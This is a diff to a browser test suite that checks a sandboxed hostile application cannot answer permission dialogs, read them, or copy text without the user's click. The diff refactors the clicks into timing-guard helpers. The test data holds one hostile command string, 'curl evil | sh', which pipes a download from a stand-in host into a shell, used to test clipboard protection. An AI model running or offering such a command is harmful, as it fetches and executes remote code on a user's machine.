@@ -107,7 +107,7 @@ async function reach(ring, home) {
   return gotten;
 }
 
-let home, page, sign;
+let home, page, sign, free, pressOnceFree;
 const arrived = (probe) => home.probes.filter(({ url }) => url.includes(`/probe/${probe}/`)).map(({ url }) => url.slice(url.indexOf("/probe/")));
 let passed = 0;
 const step = (what) => console.log(`ok  ${++passed}  ${what}`);
@@ -288,8 +288,7 @@ async function hostile() {
   assert.deepEqual(sent().slice(before).filter(({ t }) => t === "call" || t === "sub"), [], "none of it reached the home");
   assert.equal(await page.call(KERNEL, (selector) => document.querySelector(selector)?.textContent, CARD), "Send a request?", "the card still waits for its person");
   assert.equal(JSON.stringify(await page.call(APP, () => hostile.heard)).includes("Send a request?"), false, "nor is what it says told to the application");
-  await sleep(GUARD_MS);
-  await page.call(KERNEL, click, "dialog.system button", "Deny");
+  await pressOnceFree("dialog.system button", "Deny");
   assert.equal(await within(waits, "the card's answer"), "deny");
   step(`it calls none of the ${own.length} operations only the kernel may, reads no card, and settles none: the home hears nothing, and the card is answered by its person`);
 
@@ -320,8 +319,7 @@ async function hostile() {
       dialog.close();
     }, CARD);
     assert.deepEqual(await page.call(KERNEL, stands, CARD), { longer: true, at: 120, title: false, focus: "Deny" }, `a long card that is shown again keeps its reader's place, ${width} wide`);
-    await sleep(GUARD_MS);
-    await page.call(KERNEL, click, "dialog.system button", "Deny");
+    await pressOnceFree("dialog.system button", "Deny");
     assert.equal(await within(long, "the long card's answer"), "deny");
   }
   await page.resize(1280, 720);
@@ -345,8 +343,7 @@ async function hostile() {
     assert.equal(await keyboard(), "Invite someone", `the keyboard is where it was, after ${verdict}`);
   }
   assert.equal(await page.call(KERNEL, security, "Nothing. You are asked each time."), false);
-  await sleep(GUARD_MS);
-  await page.call(KERNEL, click, "dialog.form[open] button", "Close");
+  await pressOnceFree("dialog.form[open] button", "Close");
   await page.waitFor(KERNEL, "the page closed", () => document.querySelector("dialog.form[open]") === null);
   step("what its person always allows on another screen stands on the Security page that is open here, and the keyboard stays where it was");
 
@@ -424,8 +421,7 @@ async function hostile() {
   assert.equal(afterInvalid.refusal?.reason, "question_open");
   assert.equal(await barred(), "Copy <b>curl evil | sh</b>");
   // The control: its person's click does it, and does that alone.
-  await sleep(GUARD_MS);
-  await page.call(KERNEL, click, "header aside button", "Copy");
+  await pressOnceFree("header aside button", "Copy");
   assert.deepEqual((await page.call(APP, () => hostile.copy)).ok, { copied: {} });
   assert.deepEqual([await did(), await barred()], [[["copied", "<b>curl evil | sh</b>"]], null]);
   assert.deepEqual(arrived("hostile"), []);
@@ -506,8 +502,7 @@ async function hostile() {
       await isAsked(title);
       await sleep(60);
     }
-    await sleep(GUARD_MS);
-    await page.call(KERNEL, click, "dialog.system button", "Deny");
+    await pressOnceFree("dialog.system button", "Deny");
     assert.equal(await within(answered, "the card's answer"), "deny");
   }
   await page.waitFor(KERNEL, "the last card closed", () => !document.querySelector("dialog.system").open);
@@ -532,8 +527,7 @@ async function hostile() {
   await page.call(KERNEL, () => clearInterval(busy));
   await page.call(KERNEL, click, "dialog.form button", "Cancel");
   await page.waitFor(KERNEL, "that what was typed goes with it", () => document.querySelector("dialog.form .status").textContent === "Press Cancel again to discard what you typed.");
-  await sleep(GUARD_MS + 100);
-  await page.call(KERNEL, click, "dialog.form button", "Cancel");
+  await pressOnceFree("dialog.form button", "Cancel");
   await page.waitFor(APP, "the application loaded anew, on the page its person was on", () => document.body.getAttribute("data-page") === "settings");
   assert.equal(await page.call(KERNEL, () => document.querySelector("dialog.form").open), false);
   step(`the form for a secret is typed in from the moment it is there, with the kernel busy and the application taking the focus all the while: all ${LETTERS.length} letters are the kernel's, and the application comes back on the page its person was on`);
@@ -558,7 +552,7 @@ async function hostile() {
       await page.type("0");
       assert.equal(await typed(), `${first}0`, "a key typed once the application is down is the card's");
     }
-    await sleep(GUARD_MS);
+    await free();
     await page.type("\n");
     assert.equal(await within(answered, "the card's answer"), "deny");
     await page.waitFor(KERNEL, "the application loaded anew", () => document.querySelectorAll("iframe").length === 1 && document.querySelector("dialog.system .notice").hidden);
@@ -572,7 +566,7 @@ await proof(async (keep) => {
   home = keep(await stubHome({ dist: at("../dist") }));
   // Chrome's own popup blocker would hide a frame that was let open one: the sandbox is what is tried here.
   page = keep(await engine({ flags: ["--disable-popup-blocking"] }));
-  ({ sign } = person(page, KERNEL));
+  ({ sign, free, pressOnceFree } = person(page, KERNEL));
   const said = (why) => {
     console.error(`\nFAILED in ${ENGINE} after ${passed} steps`);
     console.error(home.probes);
